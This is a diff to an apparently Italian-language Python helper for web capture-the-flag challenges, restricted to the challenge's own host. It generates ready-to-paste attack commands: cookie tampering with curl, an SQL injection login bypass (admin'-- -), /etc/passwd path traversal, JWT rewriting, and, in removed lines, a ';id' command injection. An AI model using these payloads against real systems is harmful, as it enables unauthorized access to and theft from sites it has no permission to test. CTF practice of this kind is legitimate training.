@@ -267,6 +267,7 @@ def inventory(pages):
     cookie (dal server e dal JS), parametri di query, campi dei form."""
     cookies = [(c.name, c.value or "") for c in _cj]
     cnames = {n for n, _ in cookies}
+    host = urllib.parse.urlsplit(pages[0]["url"]).netloc  # resta same-origin: mai attaccare terzi
     jsck, params, forms, bigjs = set(), {}, [], ""
     for p in pages:
         b, pu = p["body"], urllib.parse.urlsplit(p["url"])
@@ -278,6 +279,8 @@ def inventory(pages):
                              for m in re.findall(r'(?:href|action)=["\']([^"\']*\?[^"\'#]+)["\']', b, re.I)]
         for u in urls:
             s = urllib.parse.urlsplit(u)
+            if s.netloc and s.netloc != host:
+                continue  # URL esterno (es. CDN/Google Fonts): non e' la challenge
             for k, v in urllib.parse.parse_qsl(s.query):
                 params[(s._replace(query="", fragment="").geturl(), k)] = v
         raw = re.findall(r'<form\b[^>]*>', b, re.I)
@@ -285,6 +288,8 @@ def inventory(pages):
         for tag, inr in zip(raw, inner):
             m = re.search(r'action=["\']([^"\']*)', tag, re.I)
             action = urllib.parse.urljoin(p["url"], m.group(1)) if (m and m.group(1)) else p["url"]
+            if urllib.parse.urlsplit(action).netloc not in ("", host):
+                continue  # form che invia a un terzo: ignora
             mm = re.search(r'method=["\']([^"\']*)', tag, re.I)
             method = (mm.group(1) if mm else "POST").upper()
             fields = []
@@ -1017,32 +1022,62 @@ def _cookie_flags(c):
 
 
 def _guida(url, inv, frags):
-    """Guida generale (input controllabili -> tecnica): cosa provare a mano."""
-    print("\n== Guida (input controllabili -> tecnica) ==")
-    cks = [n for n, _ in inv["cookies"]]
-    print(f"  cookie: {', '.join(cks) or '-'}"
-          + (f"  | impostati da JS: {', '.join(inv['jsck'])}" if inv["jsck"] else ""))
-    print(f"  parametri query: {', '.join(k for _, k in inv['params']) or '-'}")
-    ff = [f"{f['method']} {f['action'].split('/')[-1] or '/'} "
-          f"({','.join(n for n, _, _ in f['fields'])})" for f in inv["forms"]]
-    print(f"  form: {'; '.join(ff) or '-'}")
+    """Indicazioni passo per passo, semplici, costruite solo su cio' che e' stato
+    trovato: ogni passo e' una cosa da fare + il comando gia' pronto."""
+    base = url if url.endswith("/") else url + "/"
+    steps = []  # (cosa fare, comando-da-incollare)
+
+    if frags:
+        steps.append(("Metti in fila questi pezzi: sono la flag spezzata",
+                      "  ".join(frags) + "   (inizia con flag{  e finisce con } )"))
+
     if inv["jshits"]:
-        print("  segreti nel JS:")
-        for k, v in inv["jshits"]:
-            print(f"     {k} = {v}")
         cipher = next((v for k, v in inv["jshits"] if v.startswith("U2FsdGVk")), None)
         key = next((v for k, v in inv["jshits"] if k not in ("flag", "blob base64?")), None)
         if cipher and key:
-            print(f"  -> AES: nella Console del browser:  AES_decrypt('{cipher}', '{key}')")
-    if frags:
-        print("  frammenti di flag (uniscili): " + "  ".join(frags))
-    print("  tecniche da provare a mano:")
-    print("   - access control: eleva cookie/campi/parametri (false->true, n->max, ->admin) e rimanda")
-    print("   - SQLi:  admin'-- -  /  ' OR '1'='1  nei login o nei parametri  (./cysec sqli URL)")
-    print("   - LFI/cmd:  param=../../../../etc/passwd   oppure   ;id   (./cysec lfi|cmdi URL)")
-    print("   - JWT:  ./cysec jwt <token>  (alg=none / chiave debole)")
-    print("   - lato client: se il JS fa crypto, esegui il decrypt nella Console del browser")
-    print("   - request tampering:  ./cysec req  (metodo, header X-Forwarded-For, body JSON)")
+            steps.append(("Apri il sito nel browser, premi F12, vai su Console e incolla questo",
+                          f"AES_decrypt('{cipher}', '{key}')"))
+        else:
+            hits = [(k, v) for k, v in inv["jshits"] if v not in frags][:4]
+            if hits:
+                steps.append(("Guarda questi valori trovati nel JS (spesso sono chiave o password)",
+                              ";  ".join(f"{k}={v}" for k, v in hits)))
+
+    for n, v in [(n, v) for n, v in inv["cookies"] if not _SESS_CK.match(n)][:4]:
+        steps.append((f"Cambia il cookie '{n}' e ricarica la pagina",
+                      f"curl -k -i -b '{n}=admin' '{base}'   (prova anche: true, 1, 99999999)"))
+    for n in inv["jsck"][:4]:
+        steps.append((f"Il cookie '{n}' lo scrive il sito da solo: scrivilo tu grande",
+                      f"curl -k -i -b '{n}=99999999' '{base}'"))
+
+    for f in inv["forms"]:
+        pw = next((nm for nm, ty, _ in f["fields"] if ty == "password"), None)
+        if pw:
+            userf = next((nm for nm, _, _ in f["fields"] if nm != pw), "username")
+            steps.append(("Entra senza password con una SQL injection nel login",
+                          f"curl -k -i -d \"{userf}=admin'-- -&{pw}=x\" '{f['action']}'"))
+            break
+
+    for (bu, k), v in list(inv["params"].items())[:4]:
+        steps.append((f"Attacca il parametro '{k}' nell'URL",
+                      f"SQLi:  ./cysec sqli '{bu}?{k}=1'     file:  {bu}?{k}=../../../../etc/passwd"))
+
+    for c in _cj:
+        if (c.value or "").startswith("eyJ") and (c.value or "").count(".") >= 2:
+            steps.append((f"Il cookie '{c.name}' e' un token JWT: riscrivilo",
+                          f"./cysec jwt '{c.value}'"))
+            break
+
+    if not steps:
+        steps.append(("Guarda tutti gli header della risposta (la flag puo' essere li')",
+                      f"curl -k -i '{base}'"))
+        steps.append(("Esplora link e commenti nascosti del sito",
+                      f"./cysec spider '{url}'"))
+
+    print("\n== Cosa fare adesso, passo per passo ==")
+    for i, (what, cmd) in enumerate(steps, 1):
+        print(f"  {i}) {what}:")
+        print(f"       {cmd}")
 
 
 def t_auto(url=None):
@@ -1066,14 +1101,14 @@ def t_auto(url=None):
           f"segreti-JS: {len(inv['jshits'])}")
 
     if flags:
-        print(f"\n  [FLAG] trovata nel contenuto: {', '.join(flags)}")
+        print(f"\n  [FLAG] trovata nel contenuto: {', '.join(flags)}   -> fatto")
     else:
-        if frags:
-            print("\n  [~] possibile flag spezzata (uniscili): " + "  ".join(frags))
         print()
-        _auto_solve(url, inv, set(flags))
-
-    _guida(url, inv, frags)
+        got = _auto_solve(url, inv, set())
+        if got:
+            print("\n  -> fatto: flag trovata in automatico (qui sopra)")
+        else:
+            _guida(url, inv, frags)
 
     if not sys.stdin.isatty():
         return
